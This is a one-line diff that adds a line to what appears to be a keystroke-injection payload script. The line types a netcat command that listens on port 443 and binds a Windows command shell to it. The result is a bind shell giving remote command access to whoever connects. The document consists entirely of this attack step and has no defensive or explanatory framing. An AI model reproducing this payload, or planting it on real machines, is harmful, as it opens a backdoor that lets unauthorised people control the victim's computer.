@@ -1,0 +1,1 @@
+STRING nc.exe -nlvp 443 -e cmd
